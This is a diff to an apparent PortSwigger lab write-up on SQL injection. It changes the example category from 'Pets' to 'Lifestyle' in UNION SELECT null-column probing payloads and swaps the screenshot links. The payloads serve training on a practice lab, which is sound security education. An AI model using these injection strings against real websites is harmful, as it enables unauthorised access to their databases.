@@ -194,14 +194,15 @@
 ![image](https://github.com/NANDITHA90/PortSwigger-LABS/assets/85455463/85dbabec-a84c-418b-9315-f6aa2a9baaa0)
 
 **(b)** Using one and two null values will gives us Internal Server Error due to non-matching of null values with number of columns.
-  - `category='Pets'+union+select+null,null,.....<No of null occurences> --`
-  - `category=Pets+union+select+null--`
+  - `category='Lifestyle'+union+select+null,null,.....<No of null occurences> --`
+  - `category=Lifestyle+union+select+null--`
 
-![image](https://github.com/NANDITHA90/PortSwigger-LABS/assets/85455463/97d1e483-027f-4961-87b8-8561c85a6adc)
+![image](https://github.com/NANDITHA90/PortSwigger-LABS/assets/85455463/eecee6c3-8412-4411-9ad8-eba73f183f61)
 
 **(c)** Using third null will match the number of columns : 
-  - `category=Pets+union+select+null,null,null--`
+  - `category=Lifestyle'+union+select+null,null,null--`
 
-![image](https://github.com/NANDITHA90/PortSwigger-LABS/assets/85455463/1e8ec85a-3832-4355-bc21-1600d33840a9)
+![image](https://github.com/NANDITHA90/PortSwigger-LABS/assets/85455463/07199195-4feb-4979-9888-ca8863644afb)
+
 
 ***
